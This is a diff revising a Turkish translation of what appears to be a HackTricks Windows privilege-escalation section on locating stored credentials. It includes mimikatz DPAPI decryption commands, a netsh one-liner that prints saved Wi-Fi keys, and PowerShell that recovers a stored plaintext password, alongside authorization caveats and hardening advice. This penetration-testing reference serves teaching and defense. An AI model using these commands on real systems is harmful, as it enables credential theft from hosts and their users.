+**Ana parola tarafından korunan kimlik bilgisi dosyaları** genellikle şu konumlarda bulunur:
 
 ```bash
 dir C:\Users\username\AppData\Local\Microsoft\Credentials\
@@ -1459,21 +1460,21 @@ Get-ChildItem -Hidden C:\Users\username\AppData\Local\Microsoft\Credentials\
 Get-ChildItem -Hidden C:\Users\username\AppData\Roaming\Microsoft\Credentials\
 ```
 
-You can **mimikatz modülünü** `dpapi::cred` uygun `/masterkey` ile kullanarak şifresini çözebilirsiniz.\
-(root iseniz) `sekurlsa::dpapi` modülüyle **bellekten** birçok DPAPI **masterkey** çıkarabilirsiniz.
+Şifreyi çözmek için uygun `/masterkey` parametresiyle **mimikatz modülünü** `dpapi::cred` kullanabilirsiniz.\
+(root yetkisine sahipseniz) `sekurlsa::dpapi` modülüyle **bellekten** çok sayıda DPAPI **ana anahtarını** **çıkarabilirsiniz** .
 
 
 {{#ref}}
 dpapi-extracting-passwords.md
 {{#endref}}
 
-### PowerShell Kimlik Bilgileri
+### <span class="translation-source-anchor" id="powershell-credentials"></span>PowerShell Kimlik Bilgileri
 
-**PowerShell kimlik bilgileri**, şifrelenmiş kimlik bilgilerini kolayca saklama yöntemi olarak **script yazma** ve otomasyon görevlerinde sıkça kullanılır. Kimlik bilgileri **DPAPI** ile korunur; bu genellikle yalnızca oluşturuldukları bilgisayardaki aynı kullanıcı tarafından şifrelerinin çözülebileceği anlamına gelir.
+**PowerShell kimlik bilgileri** , şifrelenmiş kimlik bilgilerini kolayca saklamak için sıklıkla **betik yazma** ve otomasyon görevlerinde kullanılır. Kimlik bilgileri **DPAPI** kullanılarak korunur; bu da genellikle yalnızca oluşturuldukları bilgisayarda aynı kullanıcı tarafından çözülebilecekleri anlamına gelir.
 
-Dışa aktarılan bir kimlik bilgisi rastgele bir dosya adına veya `.xml` yoluna sahip olabilir. Bir script veya dosya envanteri böyle bir dosyaya işaret ettiğinde, `C:\Users` dizinini varsaymak yerine hesabın gerçek profil dizinini bulun: [Windows profilleri başka konumlara yerleştirebilir](https://learn.microsoft.com/en-us/windows/win32/shell/profiles-directory). Dosyanın okunabilir olması yalnızca bir ipucudur; [Windows `Export-Clixml`, şifrelenmiş bir kimlik bilgisini dışa aktaran kullanıcıya ve bilgisayara bağlar](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/export-clixml) ve kurtarılan hesabın hedef hizmette ayrıca geçerli haklara sahip olması gerekir. Rutin envanter çıkarma sırasında şifrelenmiş veya açık metin değerlerini yazdırmadan önce yolları ve ACL'leri inceleyin.
+Dışa aktarılan kimlik bilgisi herhangi bir dosya adına veya `.xml` yoluna sahip olabilir. Bir betik veya dosya envanteri bunlardan birini gösterdiğinde, `C:\Users` olduğunu varsaymak yerine hesabın gerçek profil dizinini bulun: [Windows profilleri başka konumlara yerleştirebilir](https://learn.microsoft.com/en-us/windows/win32/shell/profiles-directory). Okunabilir bir dosya yalnızca ipucu niteliğindedir; [Windows'taki `Export-Clixml`, şifrelenmiş kimlik bilgisini dışa aktaran kullanıcıya ve bilgisayara bağlar](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/export-clixml); kurtarılan her hesabın hedef hizmette ayrıca geçerli erişim haklarına sahip olması gerekir. Rutin envanter çıkarma sırasında şifrelenmiş veya açık metin değerlerini yazdırmadan önce yolları ve ACL'leri inceleyin.
 
-Bir dosyada bulunan PS kimlik bilgilerinin şifresini çözmek için şunu yapabilirsiniz:
+Bir dosyada bulunan PowerShell kimlik bilgilerini **çözmek** için şunu yapabilirsiniz:
 
 ```bash
 PS C:\> $credential = Import-Clixml -Path 'C:\pass.xml'
@@ -1486,7 +1487,7 @@ PS C:\htb> $credential.GetNetworkCredential().password
 JustAPWD!
 ```
 
-### Wifi
+### <span class="translation-source-anchor" id="wifi"></span>Wi-Fi
 
 ```bash
 #List saved Wifi using
@@ -1497,46 +1498,46 @@ netsh wlan show profile <SSID> key=clear
 cls & echo. & for /f "tokens=3,* delims=: " %a in ('netsh wlan show profiles ^| find "Profile "') do @echo off > nul & (netsh wlan show profiles name="%b" key=clear | findstr "SSID Cipher Content" | find /v "Number" & echo.) & @echo on*
 ```
 
-### Kaydedilmiş RDP Bağlantıları
+### <span class="translation-source-anchor" id="saved-rdp-connections"></span>Kaydedilmiş RDP Bağlantıları
 
-Bunları `HKEY_USERS\<SID>\Software\Microsoft\Terminal Server Client\Servers`\  
-ve `HKCU\Software\Microsoft\Terminal Server Client\Servers\` altında bulabilirsiniz.
+Bunları `HKEY_USERS\<SID>\Software\Microsoft\Terminal Server Client\Servers\`\
+ konumunda ve `HKCU\Software\Microsoft\Terminal Server Client\Servers\` içinde bulabilirsiniz
 
-### Son Çalıştırılan Komutlar
+### <span class="translation-source-anchor" id="recently-run-commands"></span>Son Çalıştırılan Komutlar
 
 ```
 HCU\<SID>\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\RunMRU
 HKCU\<SID>\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\RunMRU
 ```
 
-### **Uzak Masaüstü Kimlik Bilgisi Yöneticisi**
+### <span class="translation-source-anchor" id="remote-desktop-credential-manager"></span>**Uzak Masaüstü Kimlik Bilgisi Yöneticisi**
 
 ```
 %localappdata%\Microsoft\Remote Desktop Connection Manager\RDCMan.settings
 ```
 
-Use **Mimikatz** `dpapi::rdg` modülünü, uygun `/masterkey` ile **herhangi bir .rdg dosyasının şifresini çözmek** için kullanın\
-Bellekten **çok sayıda DPAPI masterkey çıkarabilirsiniz**; bunun için Mimikatz `sekurlsa::dpapi` modülünü kullanın
+Uygun `/masterkey` ile Mimikatz **`dpapi::rdg`** modülünü kullanarak **tüm .rdg dosyalarının şifresini çözün**\
+Mimikatz `sekurlsa::dpapi` modülüyle bellekteki **birçok DPAPI ana anahtarını ayıklayabilirsiniz**
 
-**mRemoteNG farklı bir bağlantı deposu kullanır.** `%APPDATA%\mRemoteNG` ve kullanıcının Documents klasöründeki okunabilir XML dosyalarını, `config.xml` gibi sıradan adlara sahip dosyalar da dahil olmak üzere inceleyin. Bir XML dosyasını kimlik bilgileri için aday olarak değerlendirmeden önce bağlantı şemasını ve şifrelenmiş `Password` özniteliklerini belirleyin. Saklanan değer bir DPAPI/RDCMan parolası değildir; kurtarma, dosyanın şifreleme ayarlarına ve özel bir master password kullanılıp kullanılmadığına bağlıdır. Geniş kapsamlı taramalarda şifrelenmiş değerleri yazdırmaktan kaçının.
+**mRemoteNG farklı bir bağlantı deposu kullanır.** `%APPDATA%\mRemoteNG` altındaki ve kullanıcı Belgeleri'ndeki okunabilir XML dosyalarını, `config.xml` gibi sıradan adlara sahip dosyalar da dahil olmak üzere inceleyin. Bir XML dosyasını kimlik bilgisi adayı olarak değerlendirmeden önce bağlantı şemasını ve şifrelenmiş `Password` özniteliklerini belirleyin. Saklanan değer bir DPAPI/RDCMan parolası değildir; kurtarma, dosyanın şifreleme ayarlarına ve özel bir ana parola kullanılıp kullanılmadığına bağlıdır. Geniş kapsamlı taramalar sırasında şifrelenmiş değerleri yazdırmaktan kaçının.
 
-**Remote Desktop Plus profil dışa aktarımları** kullanıcı dizinlerinde veya paylaşılan bir yönetim klasöründe okunabilir durumda olabilir. Eski bir `profiles.xml` dışa aktarımı, `ProfileName`, `Password` ve `Secure` öğelerini içeren `Data/Profile` girdilerine sahiptir. Boş olmayan bir parola öğesini, yazdırmadan veya düz metin olduğunu varsaymadan, kimlik bilgileri için aday olarak değerlendirin: [üreticinin notlarına](https://www.donkz.nl/) göre profil koruması profili oluşturan hesaba ve bilgisayara bağlanabilir veya daha gevşek yapılandırılabilir. Buna güvenmeden önce dosyanın kaynağını ve kurtarma koşullarını doğrulayın.
+**Remote Desktop Plus profil dışa aktarımları** da kullanıcı dizinlerinde veya paylaşılan bir yönetim klasöründe okunabilir olabilir. Eski bir `profiles.xml` dışa aktarımında `Data/Profile` girdileri ile `ProfileName`, `Password` ve `Secure` öğeleri bulunur. Boş olmayan bir parola öğesini, yazdırmadan ve düz metin olduğunu varsaymadan, bir kimlik bilgisi adayı olarak değerlendirin: [üreticinin notlarına](https://www.donkz.nl/) göre profil koruması, profili oluşturan hesaba ve bilgisayara bağlanabilir veya daha gevşek yapılandırılabilir. Dosyaya güvenmeden önce kaynağını ve kurtarma koşullarını doğrulayın.
 
-### Sticky Notes
+### <span class="translation-source-anchor" id="sticky-notes"></span>Yapışkan Notlar
 
-İnsanlar Windows iş istasyonlarında **parolaları** ve diğer bilgileri kaydetmek için sık sık StickyNotes uygulamasını kullanır, bunun bir veritabanı dosyası olduğunun farkında olmaz. Bu dosya `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` konumundadır ve her zaman aranıp incelenmeye değerdir.
+Kullanıcılar Windows iş istasyonlarında parolaları ve diğer bilgileri **kaydetmek** için sıklıkla Sticky Notes uygulamasını kullanır ve bunun bir veritabanı dosyası olduğunun farkında değildir. Bu dosya `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` konumunda bulunur ve aranıp incelenmeye her zaman değer.
 
-İnsanlar bazen yapışkan not uygulamalarında parola ve diğer bilgileri saklar. Microsoft'un paketlenmiş Sticky Notes uygulaması notları genellikle `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` konumunda saklar; eski veya farklı uygulamalar, LevelDB dahil olmak üzere, kullanıcı profillerinde başka depolama alanları kullanabilir. Eksik bir SQLite dosyasını notların bulunmadığına kanıt saymadan önce yüklü uygulamayı ve depolama biçimini belirleyin.
+Kullanıcılar bazen yapışkan not uygulamalarında parolaları ve diğer bilgileri kaydeder. Microsoft'un paketlenmiş Sticky Notes uygulaması notları genellikle `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` konumunda saklar; eski veya farklı uygulamalar, LevelDB dahil başka kullanıcı profili depoları kullanabilir. Eksik bir SQLite dosyasının notların bulunmadığı anlamına geldiğini varsaymadan önce yüklü uygulamayı ve depolama biçimini belirleyin.
 
-Sticky Notes, SQLite write-ahead logging kullanıyorsa yalnızca `plum.sqlite` dosyasının bir kopyası yakın zamanda kaydedilmiş notları içermeyebilir. Veritabanının tutarlı bir kopyasıyla birlikte eşleşen `plum.sqlite-wal` dosyasını da saklayın ve mevcutsa `plum.sqlite-shm` dosyasını ekleyin; paylaşılan bellek dizini yeniden oluşturulabilir, ancak WAL veritabanının kalıcı durumunun bir parçasıdır. [SQLite'ın WAL belgelerine](https://www.sqlite.org/wal.html) bakın. Hesap adı veya parola içeren bir not, yalnızca kimlik bilgileri için bir adaydır: hesabı, izin verilen erişimi ve parola tekrar kullanımını ayrıca doğrulayın. Şifrelenmiş bir parola yöneticisi kaydı, daha yüksek ayrıcalıklı bir oturumu kanıtlayabilmek için gerçek şifre çözme anahtarını ve uygulamaya özgü yorumlamayı da gerektirir.
+Sticky Notes SQLite write-ahead logging kullanıyorsa, yalnızca `plum.sqlite` dosyasının kopyalanması, yakın zamanda kaydedilmiş notları dışarıda bırakabilir. Eşleşen `plum.sqlite-wal` dosyasını veritabanının tutarlı bir kopyasıyla birlikte saklayın ve mevcutsa `plum.sqlite-shm` dosyasını da ekleyin; paylaşılan bellek dizini yeniden oluşturulabilir, ancak WAL veritabanının kalıcı durumunun bir parçasıdır. Bkz. [SQLite'ın WAL belgeleri](https://www.sqlite.org/wal.html). Hesap adı veya parola içeren bir not, yalnızca olası bir kimlik bilgisine işaret eder: hesabı, izin verilen erişimi ve parolanın yeniden kullanılıp kullanılmadığını ayrı ayrı doğrulayın. Şifrelenmiş bir parola yöneticisi kaydının daha yüksek ayrıcalıklı bir oturum açmayı kanıtlayabilmesi için ayrıca gerçek şifre çözme anahtarı ve uygulamaya özgü yorumlama gerekir.
 
 ### AppCmd.exe
 
-**AppCmd.exe'den parolaları kurtarmak için Administrator olmanız ve High Integrity düzeyinde çalıştırmanız gerektiğini unutmayın.**\
-**AppCmd.exe**, `%systemroot%\system32\inetsrv\` dizininde bulunur.\
+**AppCmd.exe'den parolaları kurtarmak için Yönetici olmanız ve Yüksek Bütünlük düzeyinde çalıştırmanız gerektiğini unutmayın.**\
+**AppCmd.exe** , `%systemroot%\system32\inetsrv\` dizininde bulunur.\
 Bu dosya varsa, bazı **kimlik bilgileri** yapılandırılmış ve **kurtarılabilir** olabilir.
 
-Bu kod [**PowerUP**](https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1) kaynağından alınmıştır:
+Bu kod [**PowerUP**](https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1)'tan alınmıştır:
 
 ```bash
 function Get-ApplicationHost {
@@ -1618,8 +1619,8 @@ function Get-ApplicationHost {
 
 ### SCClient / SCCM
 
-`C:\Windows\CCM\SCClient.exe` dosyasının mevcut olup olmadığını kontrol edin .\
-Yükleyiciler **SYSTEM ayrıcalıklarıyla çalıştırılır**, birçoğu **DLL Sideloading'e karşı savunmasızdır (Bilgi kaynağı:** [**https://github.com/enjoiz/Privesc**](https://github.com/enjoiz/Privesc)**).**
+`C:\Windows\CCM\SCClient.exe` dosyasının mevcut olup olmadığını kontrol edin.\
+Yükleyiciler **SYSTEM ayrıcalıklarıyla çalıştırılır**, birçoğu **DLL Yan Yüklemesine karşı savunmasızdır (bilgi kaynağı** [**https://github.com/enjoiz/Privesc**](https://github.com/enjoiz/Privesc)**).**
 
 ```bash
 $result = Get-WmiObject -Namespace "root\ccm\clientSDK" -Class CCM_Application -Property * | select Name,SoftwareVersion
@@ -1627,79 +1628,79 @@ if ($result) { $result }
 else { Write "Not Installed." }
 ```
 
-## Dosyalar ve Kayıt Defteri (Kimlik Bilgileri)
+## <span class="translation-source-anchor" id="files-and-registry-credentials"></span>Dosyalar ve Kayıt Defteri (Kimlik Bilgileri)
 
-### Destek aracı kayıt defteri kimlik bilgisi kalıntıları
+### <span class="translation-source-anchor" id="support-tool-registry-credential-artifacts"></span>Destek aracı kayıt defteri kimlik bilgisi kalıntıları
 
-Bazı eski uzaktan destek kurulumları, sabit uygulama kayıt defteri anahtarlarında parola ile ilgili değer adlarını saklar. Örneğin, [satıcının kayıt defteri anahtarı açıklamasına](https://community.teamviewer.com/English/discussion/82264/specification-on-cve-2019-18988) göre TeamViewer'ın `SecurityPasswordAES` değeri, 9'dan önceki sürümlerde yapılandırılmış statik bir oturum parolasını belirtirdi. Bir değer adı işareti yalnızca inceleme için bir ipucudur: bu kimlik bilgisini değerlendirmeden önce yüklü sürümü, okunabilir değer verisini, biçimi ve geçerli kimlik doğrulama davranışını doğrulayın. Uzaktan destek parolasından daha ayrıcalıklı bir Windows hesabına geçiş için ayrıca parolanın gerçekten yeniden kullanılması ve bu hesap için yetkilendirme gerekir. Şifreli metni ve kurtarılan parolaları rutin envanter çıktısına eklemeyin.
+Bazı eski uzaktan destek kurulumları, sabit uygulama kayıt defteri anahtarlarında parolayla ilgili değer adlarını saklar. Örneğin, satıcının [kayıt defteri anahtarı açıklamasına](https://community.teamviewer.com/English/discussion/82264/specification-on-cve-2019-18988) göre, TeamViewer'ın `SecurityPasswordAES` değeri 9'dan önceki sürümlerde yapılandırılmış statik bir oturum parolasını gösteriyordu. Bir değer adı işareti yalnızca incelemeye yönelik bir ipucudur: söz konusu kimlik bilgisini değerlendirmeden önce kurulu sürümü, okunabilir değer verilerini, biçimi ve mevcut kimlik doğrulama davranışını doğrulayın. Uzaktan destek parolasından daha ayrıcalıklı bir Windows hesabına geçiş için ayrıca parolanın gerçekten yeniden kullanılıyor olması ve söz konusu hesap için yetkilendirme gerekir. Şifreli metinleri ve kurtarılan parolaları olağan numaralandırma çıktısına dahil etmeyin.
 
-### Korunan sayfalara sahip paylaşılan elektronik tablolar
+### <span class="translation-source-anchor" id="shared-spreadsheets-with-protected-sheets"></span>Korunan sayfalar içeren paylaşılan elektronik tablolar
 
-Okunabilir bir paylaşılan çalışma kitabının hesap verileri içerdiğinden şüpheleniliyorsa **dosya şifrelemesini**, çalışma sayfası korumasından veya gizli sütunlardan ayırın. [Microsoft'un belirttiğine göre](https://support.microsoft.com/en-us/excel/protection-and-security-in-excel) çalışma sayfası koruması düzenlemeyi denetler ve bir güvenlik özelliği değildir; tek başına çalışma kitabı içeriğinin şifreli olduğunu göstermez. Yalnızca yetkili olduğunuz, ilgili dosyaları inceleyin ve geniş kapsamlı envanter sırasında olası gizli bilgileri yazdırmaktan kaçının. Okunabilir bir `.xlsx` yolu, korumalı bir sayfa veya gizli bir sütun tek başına kimlik bilgilerinin mevcut olduğunu ya da herhangi bir hesabın daha yüksek ayrıcalıklara sahip olduğunu kanıtlamaz; gerçek verileri ve geçerli hesap haklarını ayrı ayrı doğrulayın.
+Okunabilir bir paylaşılan çalışma kitabının hesap verileri içerdiğinden şüpheleniliyorsa, **dosya şifrelemesini** çalışma sayfası korumasından veya gizli sütunlardan ayırın. [Microsoft'un belirttiğine](https://support.microsoft.com/en-us/excel/protection-and-security-in-excel) göre, çalışma sayfası koruması düzenlemeyi denetler ve bir güvenlik özelliği değildir; tek başına çalışma kitabı içeriğinin şifrelendiğini göstermez. Yalnızca yetkili ve konuyla ilgili dosyaları inceleyin; geniş kapsamlı numaralandırma sırasında olası gizli bilgileri yazdırmaktan kaçının. Okunabilir bir `.xlsx` yolu, korumalı bir sayfa veya gizli bir sütun tek başına kimlik bilgilerinin var olduğunu ya da herhangi bir hesabın daha yüksek ayrıcalıklara sahip olduğunu kanıtlamaz; gerçek verileri ve mevcut hesap haklarını ayrı ayrı doğrulayın.
 
-### CI sunucusunda saklanan değişiklik yamaları
+### <span class="translation-source-anchor" id="ci-server-retained-change-patches"></span>CI sunucusunda saklanan değişiklik yamaları
 
-Bir CI sunucusu, derleme tamamlandıktan sonra bile gönderilen kaynak değişikliklerini veri dizininde saklayabilir. [TeamCity,](https://www.jetbrains.com/help/teamcity/teamcity-data-directory.html) `system/changes` dizinini uzaktan çalıştırma değişikliklerinin depolandığı yer olarak belgeliyor; veri dizini yapılandırılabilir ve mutlaka `ProgramData` altında bulunmaz. Okunabilir bir yama, kimlik bilgisi dosyasına, şifreleme anahtarına veya ikisini kullanan bir betiğe yapılan eklenmiş ya da kaldırılmış başvuruları koruyabilir. Örneğin, PowerShell'deki `ConvertTo-SecureString -Key` iş akışı AES anahtarını da şifrelenmiş dizeyi de gerektirir; [Microsoft,](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/convertfrom-securestring) anahtarın ayrı olarak sağlandığını belgeliyor. Önce yalnızca erişilebilir yama adlarını inceleyin, ardından yetkiniz kapsamında ilgili içeriği inceleyin; rutin envanter çıktısına gizli bilgileri eklemeyin. Bir yama yolu, şifrelenmiş bir değer veya anahtar başvurusu tek başına geçerli bir kimlik bilgisini ya da daha yüksek ayrıcalıklara erişimi kanıtlamaz. Veri dizini ACL'lerini kısıtlayın ve derleme değişikliklerine gizli bilgi eklemekten kaçının.
+Bir CI sunucusu, derleme tamamlandıktan sonra bile gönderilen kaynak değişikliklerini veri dizininde saklayabilir. [TeamCity belgelerinde](https://www.jetbrains.com/help/teamcity/teamcity-data-directory.html) `system/changes`, uzaktan çalıştırma değişikliklerinin saklandığı yer olarak açıklanır; veri dizini yapılandırılabilir ve mutlaka `ProgramData` altında bulunması gerekmez. Okunabilir bir yama, kimlik bilgisi dosyasına, şifreleme anahtarına veya her ikisini de kullanan bir betiğe yapılan kaldırma ya da ekleme başvurularını koruyabilir. Örneğin, PowerShell `ConvertTo-SecureString -Key` iş akışı, AES anahtarının yanı sıra şifrelenmiş dizgeyi de gerektirir; [Microsoft,](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/convertfrom-securestring) anahtarın ayrı olarak sağlandığını belgeliyor. Önce yalnızca erişilebilir yama adlarını gözden geçirin; ardından, rutin listeleme çıktısında sırları yazdırmadan, yetkiniz dahilinde ilgili içeriği inceleyin. Bir yama yolu, şifrelenmiş değer veya anahtar başvurusu tek başına geçerli bir kimlik bilgisini ya da daha yüksek ayrıcalıklı erişimi kanıtlamaz. Veri dizini ACL'lerini kısıtlayın ve derleme değişikliklerine sırları eklemekten kaçının.
 
-### Özel yerel yönetici parolası rotasyonu
+### <span class="translation-source-anchor" id="custom-local-administrator-password-rotation"></span>Özel yerel yönetici parolası döndürme
 
-Kurum içinde geliştirilmiş bir parola döndürücü, şifrelenmiş bir yerel yönetici parolasını yerel bir hizmette saklarken veri deposu kimlik bilgilerini okunabilir bir `.env` dosyasında veya güncelleyici ikilisinin yanında tutabilir. Güncelleyicinin zamanlanmış görevini, hesabını, yapılandırma ACL'lerini, dinleyicisini ve veri deposu izinlerini birlikte inceleyin. Yalnızca loopback üzerinde dinleyen bir veri deposuna, geçerli kimlik bilgilerine sahip yerel bir kullanıcı yine de erişebilir; ancak kimlik doğrulama tek başına ilgili kayıtları okuma iznini kanıtlamaz. Şifreleme tohumu veya anahtar malzemesi şifreli metnin yanında erişilebiliyorsa şifrelemeye güvenmeden önce tam anahtar türetme yöntemini inceleyin. Açığa çıkmış bir tohumdan Go'nun [`math/rand`](https://pkg.go.dev/math/rand) paketini kullanarak deterministik biçimde AES anahtarı türeten bir yöntem bu parolayı korumaya uygun değildir; Go, bu paketin güvenlik açısından hassas rastgelelik için uygun olmadığını belgeliyor. Kurtarılan herhangi bir parolayı bir ayrıcalık yükseltme yolu olarak değerlendirmeden önce güncel olduğunu ve yerel Administrators grubu hesabına ait olduğunu doğrulayın. Zamanlanmış bir görev, `.env` yolu veya şifrelenmiş bir blob bu koşulların hiçbirini tek başına kanıtlamaz. Parolaları ve anahtar malzemesini rutin envanter çıktısına eklemeyin.
+Kurum içinde geliştirilmiş bir parola döndürücü, şifrelenmiş bir yerel yönetici parolasını yerel bir hizmette saklarken veri deposu kimlik bilgilerini okunabilir bir `.env` dosyasında veya güncelleyici ikilisinin yanında tutabilir. Güncelleyicinin zamanlanmış görevini, hesabını, yapılandırma ACL'lerini, dinleyicisini ve veri deposu izinlerini birlikte inceleyin. Yalnızca döngüsel arabirimde dinleyen bir veri deposuna, geçerli kimlik bilgilerine sahip yerel bir kullanıcı yine de erişebilir; ancak kimlik doğrulaması tek başına ilgili kayıtları okuma iznini kanıtlamaz. Şifreleme tohumu veya anahtar malzemesi şifreli metnin yanında erişilebiliyorsa, şifrelemeye güvenmeden önce tam anahtar türetme yöntemini inceleyin. Açığa çıkmış bir tohumdan Go'nun [`math/rand`](https://pkg.go.dev/math/rand) paketini kullanarak deterministik biçimde AES anahtarı türeten bir şema, bu parolayı korumaya uygun değildir; Go, bu paketin güvenliğe duyarlı rastgelelik gerektiren işler için uygun olmadığını belgeliyor. Kurtarılan bir parolayı ayrıcalık yükseltme yolu olarak değerlendirmeden önce, parolanın güncel olduğunu ve yerel Administrators grubu hesabına ait olduğunu doğrulayın. Zamanlanmış bir görev, `.env` yolu veya şifrelenmiş bir veri bloğu bu koşulların hiçbirini tek başına kanıtlamaz. Parolaları ve anahtar malzemesini rutin listeleme çıktısının dışında tutun.
 
-Yönetilen yerel yönetici parolaları için [Windows LAPS](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-concepts-overview) kullanın. Dizin veya Entra tabanlı depolama ve erişim denetimleri, özel bir yerel veri deposundan farklıdır; benzer şekilde, [Elasticsearch rolleri](https://www.elastic.co/guide/en/elasticsearch/reference/current/authorization.html/) de kimliği doğrulanmış bir veri deposu kullanıcısının belirli bir indeksi okuyup okuyamayacağına karar verir.
+Yönetilen yerel yönetici parolaları için [Windows LAPS](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-concepts-overview) kullanın. Dizin veya Entra destekli depolama alanı ve erişim denetimleri, özel bir yerel veri deposununkilerden farklıdır; [Elasticsearch rolleri](https://www.elastic.co/guide/en/elasticsearch/reference/current/authorization.html/) de kimliği doğrulanmış bir veri deposu kullanıcısının belirli bir dizini okuyup okuyamayacağını belirler.
 
-### Java sunucusu eklenti arşivleri ve kimlik bilgisi yeniden kullanımı
+### <span class="translation-source-anchor" id="java-server-plugin-archives-and-credential-reuse"></span>Java sunucusu eklenti arşivleri ve kimlik bilgilerinin yeniden kullanımı
 
-Bazı Java sunucusu eklentileri, sunucunun `plugins` dizininde JAR arşivleri olarak dağıtılır. Okunabilir özel bir eklenti, gömülü hizmet kimlik bilgisi içeren yapılandırma veya bayt kodu barındırabilir. Arşivi yalnızca yetkiniz varsa inceleyin ve kurtarılan gizli bilgileri rutin envanter çıktısına eklemeyin. Bir eklenti yolu tek başına gizli bir bilginin mevcut olduğunu kanıtlamaz; kurtarılan bir hizmet parolası da yalnızca daha ayrıcalıklı bir hesap için geçerliyse daha yüksek ayrıcalıklara erişim sağlar. İlgili dosya ACL'lerini kontrol edin ve yeniden kullanılan kimlik bilgilerini farklı gizli bilgilerle değiştirin. Dizin yapısı için [PaperMC'nin eklenti yükleme kılavuzuna](https://docs.papermc.io/paper/adding-plugins/), arşiv içeriği için [Oracle'ın JAR belgelerine](https://docs.oracle.com/javase/8/docs/technotes/guides/jar/index.html) bakın.
+Bazı Java sunucusu eklentileri, sunucunun `plugins` dizininde JAR arşivleri olarak dağıtılır. Okunabilir özel bir eklenti, gömülü bir hizmet kimlik bilgisi içeren yapılandırma veya bayt kodu barındırabilir. Arşivi yalnızca yetkiniz varsa inceleyin ve kurtarılan sırları rutin listeleme çıktısının dışında tutun. Bir eklenti yolu tek başına bir sırrın varlığını kanıtlamaz; kurtarılan bir hizmet parolası da yalnızca daha ayrıcalıklı bir hesap için geçerliyse daha yüksek ayrıcalıklar sağlar. İlgili dosya ACL'lerini denetleyin ve yeniden kullanılan kimlik bilgilerini farklı sırlarla değiştirin. Dizin düzeni için [PaperMC'nin eklenti kurulum kılavuzuna](https://docs.papermc.io/paper/adding-plugins/), arşiv içeriği içinse [Oracle'ın JAR belgelerine](https://docs.oracle.com/javase/8/docs/technotes/guides/jar/index.html) bakın.
 
-### Openfire gömülü veritabanı kimlik bilgileri
+### <span class="translation-source-anchor" id="openfire-embedded-database-credentials"></span>Openfire gömülü veritabanı kimlik bilgileri
 
-Gömülü veritabanını kullanan bir Openfire kurulumu, `openfire.script` dosyasını `Openfire\embedded-db` altında tutabilir. Geçerli hesap dosyayı okuyabiliyorsa `OFUSER` kayıtlarını ve `passwordKey` özelliğini birlikte inceleyin. Openfire'ın [kullanıcı sağlayıcısı belgelerinde](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/openfire/user/DefaultUserProvider.html) parolaların düz metin olarak saklanabileceği veya bu özellikte tutulan bir anahtarla şifrelenebileceği belirtiliyor. Kurtarılan bir parola, yalnızca daha ayrıcalıklı bir kimlik için hâlâ geçerliyse ayrıcalık yükseltme açısından önem taşır; dosya adı tek başına ne okuma erişimini ne de kimlik bilgisinin yeniden kullanıldığını kanıtlar. Yol bir envanter ipucudur; veritabanı içeriğini ve kimlik bilgilerini rutin envanter çıktısına eklemeyin.
+Gömülü veritabanı kullanan bir Openfire kurulumu, `openfire.script` dosyasını `Openfire\embedded-db` altında tutabilir. Geçerli hesap dosyayı okuyabiliyorsa `OFUSER` kayıtlarını ve `passwordKey` özelliğini birlikte inceleyin. Openfire'ın [kullanıcı sağlayıcısı belgelerine](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/openfire/user/DefaultUserProvider.html) göre parolalar düz metin olarak saklanabilir veya bu özellikte tutulan bir anahtarla şifrelenebilir. Kurtarılan bir parola, yalnızca daha yüksek ayrıcalıklı bir kimlik için hâlâ geçerliyse ayrıcalık yükseltme açısından önem taşır; tek başına dosya adı ne dosyayı okuyabildiğinizi ne de kimlik bilgilerinin yeniden kullanıldığını kanıtlar. Yol, envanter için bir ipucudur; veritabanı içeriğini ve kimlik bilgilerini rutin numaralandırma çıktısına eklemeyin.
 
-Ayrı `Openfire\conf\openfire.xml` dosyası, harici bir veritabanı kullanılsa bile yönetici konsolunun yapılandırılmış bağlantı noktalarını ve bağlandığı arayüzü gösterebilir. Openfire genellikle yönetici konsolunu loopback'e bağlar; dinleyici çalışıyorsa yerel bir hesap yine de bu adrese erişebilir. Gerçek dinleyiciyi, yetkili yönetici rolünü, eklenti yükleme politikasını ve Openfire hizmetinin kimliğini birlikte kontrol edin. Eklenti yükleyebilen bir yönetici, eklenti kodunun hizmet bağlamında çalışmasına neden olabilir; hizmet LocalSystem olarak çalışıyorsa bu bağlam yüksek ayrıcalıklara sahip olabilir. Eşleşen bir hesap parolası veya okunabilir bir yapılandırma yolu tek başına yönetici konsoluna erişimi ya da kod yürütmeyi kanıtlamaz. Satıcının [kurulum ve eklenti yönetimi kılavuzuna](https://download.igniterealtime.org/openfire/docs/latest/documentation/install-guide.html) ve [eklenti yükleme API özelliğine](https://download.igniterealtime.org/openfire/docs/latest/documentation/javadoc/org/jivesoftware/admin/servlet/PluginServlet.html) bakın.
